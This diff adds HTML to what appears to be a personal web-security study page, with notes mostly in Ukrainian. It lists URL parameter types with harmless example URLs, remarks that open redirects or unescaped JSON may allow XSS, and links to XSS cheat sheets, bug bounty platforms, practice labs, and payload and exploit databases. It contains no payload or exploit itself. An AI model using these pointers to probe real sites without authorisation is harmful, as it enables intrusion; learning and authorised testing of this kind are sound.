+						<p class="pm-0">
+							https://example.com/blog?page=2 <br> https://example.com/login?return=dashboard <br> https://example.com/redirect?url=https://google.com
+						</p>
+					</div>
+					<div class="block_two">
+						<p class="pm-0">Якщо сайт дозволяє JavaScript у редиректах, можливий Open Redirect XSS.	</p>
+					</div>
+		</div>
+
+		<div id="Comments_and_text" class="d-none">
+				<p><span class="one"><span class="comment">URL PARAMETERS</span> / Comments and text</span></p>
+					<p class="pm-0"><span class="two_s">comment, message, text, content, description</span></p>
+					<div class="block_two">
+						<p class="pm-0">Використовуються для введення текстових повідомлень, часто можуть бути вразливими.</p>
+					</div>
+					<p class="pm-0"><span class="two_s">Examples URL</span></p>
+					<div class="block_two">
+						<p class="pm-0">
+							https://example.com/review?comment=great+product <br> https://example.com/feedback?message=hello <br> https://example.com/post?text=interesting
+						</p>
+					</div>
+		</div>
+
+
+		<div id="Dates_and_time" class="d-none">
+				<p><span class="one"><span class="comment">URL PARAMETERS</span> / Dates and time</span></p>
+					<p class="pm-0"><span class="two_s">date, time, timestamp, start, end</span></p>
+					<div class="block_two">
+						<p class="pm-0">Використовуються для встановлення періодів.</p>
+					</div>
+					<p class="pm-0"><span class="two_s">Examples URL</span></p>
+					<div class="block_two">
+						<p class="pm-0">https://example.com/events?date=2024-01-01 <br> https://example.com/reservations?start=12:00&end=14:00</p>
+					</div>
+		</div>
+
+		<div id="Language" class="d-none">
+				<p><span class="one"><span class="comment">URL PARAMETERS</span> / Language</span></p>
+					<p class="pm-0"><span class="two_s">lang, locale</span></p>
+					<div class="block_two">
+						<p class="pm-0">Використовуються для встановлення мови інтерфейсу.</p>
+					</div>
+					<p class="pm-0"><span class="two_s">Examples URL</span></p>
+					<div class="block_two">
+						<p class="pm-0">https://example.com/home?lang=en <br> https://example.com/page?locale=fr</p>
+					</div>
+		</div>
+
+
+		<div id="JSON" class="d-none">
+				<p><span class="one"><span class="comment">URL PARAMETERS</span> / JSON</span></p>
+					<p class="pm-0"><span class="two_s">data, config, settings</span></p>
+					<div class="block_two">
+						<p class="pm-0">Використовуються для передачі JSON-об'єктів у URL.</p>
+					</div>
+					<p class="pm-0"><span class="two_s">Examples URL</span></p>
+					<div class="block_two">
+						<p class="pm-0">https://example.com/settings?config={"theme":"dark"} <br> https://example.com/api?data={"user":"admin"}</p>
+					</div>
+					<div class="block_two">
+						<p class="pm-0">Якщо сайт не екранує JSON, можлива JSON-based XSS.</p>
+					</div>
+		</div>
+
+
+
+<!-- ## **📌 Як знайти параметри на сайті?**
+1️⃣ **Подивитися URL у браузері**
+   - Спробуй різні сторінки, зміни параметри.
+
+2️⃣ **Перевірити HTML-код (`view-source:`)**
+   - Шукай `action="..."` у формах, наприклад:
+     ```html
+     <form action="/search" method="GET">
+     ```
+3️⃣ **Відкрити DevTools → Network → XHR**
+   - Дивись запити API, де використовуються параметри. -->
+
+
+</div>
+
+
+
+	 <div> <!-- TOOLS . TOOLS . TOOLS . TOOLS . TOOLS . TOOLS . TOOLS -->
+			 <!-- XSS_Templates -->
+			 <div id="XSS_Templates" class="d-none">
+					 <p class="p-0"><span class="one"><span class="comment">TOOLS / </span>XSS Templates</span></p><br>
+						 <div class="block_two">
+							 <a href="https://portswigger.net/web-security/cross-site-scripting/cheat-sheet" class="link" target="_blank">portswigger.net</a>
+						 </div>
+			 </div>
+
+			 <!-- Reports -->
+			 <div id="Reports" class="d-none">
+					 <p class="p-0"><span class="one"><span class="comment">TOOLS / </span>Reports</span></p><br>
+						 <div class="block_two">
+							 <a href="https://github.com/reddelexc/hackerone-reports/blob/master/tops_by_bug_type/TOPXSS.md" class="link" target="_blank">github.com #1</a><br>
+							 <a href="https://github.com/reddelexc/hackerone-reports/blob/master/tops_by_bug_type/TOPXXE.md" class="link" target="_blank">github.com #2</a>
+						 </div>
+			 </div>
+		</div>
+
+
+
+
+
+		<!-- <div id="qwerty" class="d-none">
+				<p><span class="one"><span class="comment">qwerty</span> / qwerty</span></p>
+					<p class="pm-0"><span class="two_s">qwerty</span></p>
+					<div class="block_two">
+						<p class="pm-0">
+							<span class="green_two">qwerty</span>
+						</p>
+					</div>
+
+
+					<p class="pm-0"><span class="two_s">link</span></p>
+					<div class="block_two">
+						<p class="pm-0">
+							qwerty - <a href="qwerty" class="link" target="_blank">qwerty</a><br>
+						</p>
+					</div>
+		</div> -->
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+<!-- <div>
+		<div id="qwerty" class="d-none">
+				<p><span class="one"><span class="comment">qwerty</span> / qwerty</span></p>
+				  <p class="pm-0"><span class="two_s">qwerty</span></p>
+					<div class="block_two">
+						<p class="pm-0">
+							<span class="green_two">qwerty</span>
+						</p>
+
+					<p class="pm-0"><span class="two_s">qwerty</span></p>
+					<div class="block_two">
+						<p class="pm-0">
+							<a href="qwerty" class="link" target="_blank">qwerty</a><br>
+						</p>
+					</div>
+		</div>
+</div> -->
+
+
+
+
+
+<div id="Link" class="d-none">
+		<p><span class="one">Link</span></p>
+		<span class="two_s">Bug Bounty</span>
+		<div class="block_two">
+			<p class="p-0">
+				<a href="https://www.hackerone.com/" target="_blank" class="link">hackerone.com</a> <span class="comment">// Main</span> <br>
+				&nbsp; <a href="https://www.linkedin.com/company/hackerone/about/" class="link">linkedin.com</a> <span class="comment">// linkedin</span> <br>
+				&nbsp; <a href="https://twitter.com/Hacker0x01" class="link">twitter.com</a> <span class="comment">// X - twitter</span> <br>
+				&nbsp; <a href="https://hackerone.com/directory/programs" class="link">hackerone.com</a> <span class="comment">// Programs</span> <br>
+				&nbsp; <a href="https://docs.hackerone.com/en/" class="link">hackerone.com</a> <span class="comment">// Docs</span> <br><br>
+
+				<a href="https://bugbounty.kz/ru" class="link">bugbounty.kz</a> <br>
+				<a href="https://bugbounty.ru/" class="link">bugbounty.ru</a> <br>
+				<a href="https://felixreda.eu/2018/12/eu-fossa-bug-bounties/" class="link">felixreda.eu</a> <br>
+				<a href="https://www.intigriti.com/" class="link">intigriti.com</a> <br>
+			</p>
+		</div>
+
+		<span class="two_s">Company</span>
+		<div class="block_two">
+			<p class="p-0">
+				<a href="https://cybersec.kz/#services" class="link">cybersec.kz</a> <br>
+				<a href="https://cyberpoly.ru/" class="link">cyberpoly.ru</a> <br>
+				<a href="https://blog.deteact.com/" class="link">deteact.com</a> <br>
+			</p>
+		</div>
+
+
+		<span class="two_s">Learn</span>
+		<div class="block_two">
+			<p class="p-0">
+				<a href="https://standoff365.com/" class="link">standoff365</a> <br>
+				<a href="https://www.edx.org/learn/hackerone" class="link">edx.org</a> <br>
+				<a href="https://habr.com/ru/companies/rvision/articles/560448/" class="link">habr.com</a> <br>
+				<a href="https://habr.com/ru/companies/pvs-studio/articles/464555/" class="link">habr.com</a> <span class="comment">// Parser PVS-Studio</span> <br>
+				<a href="https://www.youtube.com/@CYBERDEN20/videos" class="link">youtube.com</a> <span class="comment">// CYBERDEN 2.0</span> <br><br>
+				<a href="https://hackerone.com/hacktivity/overview?queryString=disclosed%3Atrue&sortField=latest_disclosable_activity_at&sortDirection=DESC&pageIndex=0" class="link">hackerone.com</a> <span class="comment">// Reports</span> <br>
+				<a href="https://github.com/reddelexc/hackerone-reports" class="link">github.com</a> <span class="comment">// Reports</span> <br>
+				<a href="https://portswigger.net/web-security/web-cache-deception#detecting-normalization-by-the-cache-server" class="link">portswigger.net</a> <span class="comment">// access to info</span><br>
+
+			</p>
+		</div>
+
+		<span class="two_s">Sandbox</span>
+		<div class="block_two">
+			<p class="p-0">
+				<a href="https://codesandbox.io/p/sandbox/xss-c2wggs?file=%2Fpackage.json" class="link" target="_blank">codesandbox.io</a><br>
+				<a href="https://xss-game.appspot.com/" class="link" target="_blank">xss-game.appspot.com</a><br>
+				<a href="https://alf.nu/alert1?world=alert&level=alert0" class="link" target="_blank">alf.nu</a><br>
+				<a href="http://prompt.ml/0" class="link" target="_blank">prompt.ml</a><br>
+				<a href="https://xss-quiz.int21h.jp/" class="link" target="_blank">xss-quiz.int21h.jp</a><br>
+				<a href="http://sudo.co.il/xss/" class="link" target="_blank">sudo.co</a><br>
+				<a href="http://vulnweb.com/" class="link" target="_blank">vulnweb.com</a><br>
+				<a href="https://owasp.org/www-project-webgoat/" class="link" target="_blank">owasp.org</a><br>
+				<a href="https://tryhackme.com/" class="link" target="_blank">tryhackme.com</a><br>
+				<a href="https://github.com/digininja/DVWA" class="link" target="_blank">github.com</a><br>
+				<a href="https://sourceforge.net/projects/bwapp/" class="link" target="_blank">sourceforge.net</a><br>
+				<a href="https://www.hackthebox.com/" class="link" target="_blank">hackthebox.com</a><br>
+			</p>
+		</div>
+
+
+		<span class="two_s">Tools</span>
+		<div class="block_two">
+			<p class="p-0">
+				<a href="https://github.com/swisskyrepo/PayloadsAllTheThings" class="link">github.com</a> - Payloads <br>
+				<a href="https://www.exploit-db.com/" class="link">www.exploit-db.com</a> - база даних публічних експлойтів <br>
+				<a href="https://attack.mitre.org/" class="link">attack.mitre.org</a> - база технік атак <br>
+			</p>
+		</div>
+
+</div>
+
+
+
+			<footer>
+					<ul class="list_footer foo">
+						<li><a class="icon" href="../../../vitruviano/skills/skills.html">&#10700;</a></li>
+						<li><a class="icon" href="note.html">&#128458;</a></li>
+						<li><a class="icon" href="../../../info.html">&#128712;</a></li>
+						<li><a class="icon" target="_blank" href="anki.html">&#9398;</a></li>
+						<li><a class="icon content show_popup" href="Link">&#9409;</a></li>
+					</ul>
+			</footer>
+
+
+<!-- &nbsp; &lt; &gt; -->
+<a class="left" href="../../../man.html">&#11144;</a>
+			</div>
+
+
+
+			<script type="text/javascript" src="../../../jquery.min.js"></script>
+			<script type="text/javascript" src="fancybox/jquery.fancybox-1.3.4.pack.js"></script>
+			<link rel="stylesheet" type="text/css" href="fancybox/jquery.fancybox-1.3.4.css" media="screen" />
+			<script type="text/javascript">
+			jQuery(document).ready(function() {
+				jQuery(".fancybox").fancybox();
+			});
+			</script>
+
+
+		<!-- Output in window -->
+			<script>
+			var triggerTabList = [].slice.call(document.querySelectorAll('.show_popup'))
+			triggerTabList.forEach(function(triggerEl) {
+				triggerEl.addEventListener('click', function(e) {
+					e.preventDefault();
+
+					var tab = $(this).attr('href');
+					$("#show_info .info").html($(`#${tab}`).html());
+
+					let el = document.getElementById('show_info');
+
+					var tab = $(this).attr('href');
+					$("#show_info .info").html($(`#${tab}`).html());
+
+				});
+
+			});
+
+			// function printText(el) {
+			// 	let letterTimeout = 5
+			// 	let text = el.innerHTML
+			// 	let i = 1
+			// 	let print__fn = function() {
+			// 		if (i <= text.length) {
+			// 			el.innerHTML = text.substr(0, i);
+			// 			setTimeout(arguments.callee, letterTimeout);
+			// 		}
+			// 		i++;
+			// 	}
+			// 	print__fn() // init
+			// };
+			</script>
+
+
+
+			<!-- 	<script>
+			$("#show_info").hide();
+
+			var triggerTabList = [].slice.call(document.querySelectorAll('.show_popup'))
+			triggerTabList.forEach(function(triggerEl) {
+				triggerEl.addEventListener('click', function(e) {
+					e.preventDefault();
+
+			$("#show_info").hide("fast");
+					var tab = $(this).attr('href');
+					$("#show_info .info").html($(`#${tab}`).html());
+					$("#show_info").show("fast");
+				});
+
+			});
+
+
+				document.querySelector('.close').addEventListener('click', function(e) {
+					e.preventDefault();
+			$("#show_info").hide("fast");
+
+				});
+			</script> -->
+
+</body>
+
+</html>
